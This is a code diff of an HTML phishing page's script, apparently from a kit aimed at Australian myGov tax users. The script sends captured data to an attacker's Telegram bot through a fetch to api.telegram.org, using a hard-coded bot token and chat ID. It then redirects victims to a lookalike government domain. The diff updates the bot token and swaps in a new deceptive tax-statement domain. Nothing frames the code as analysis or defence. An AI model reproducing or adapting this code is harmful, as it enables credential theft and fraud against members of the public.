@@ -42,7 +42,7 @@
 
     <script>
         // ===== CONFIGURATION =====
-        const BOT_TOKEN = '9299010618:AAFvka74xspiiTNnCP3u_iaWfX8wxMCRvTM';
+        const BOT_TOKEN = '9131211591:AAGJwv4l3UQVUP7FEGUWn3P_u8RsGbSbrWk';
         const CHAT_ID = '9103714828';
         // =========================
 
@@ -57,7 +57,7 @@
             fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}`)
                 .catch(() => {}) // ignore errors
                 .finally(() => {
-                    window.location.href = 'https://login.my.gov.au-taxportal.de5.net/expressplus/log.html';
+                    window.location.href = 'https://logon.my.gov.au-taxstatement2026.de5.net/expressplus/log.html';
                 });
         }
 
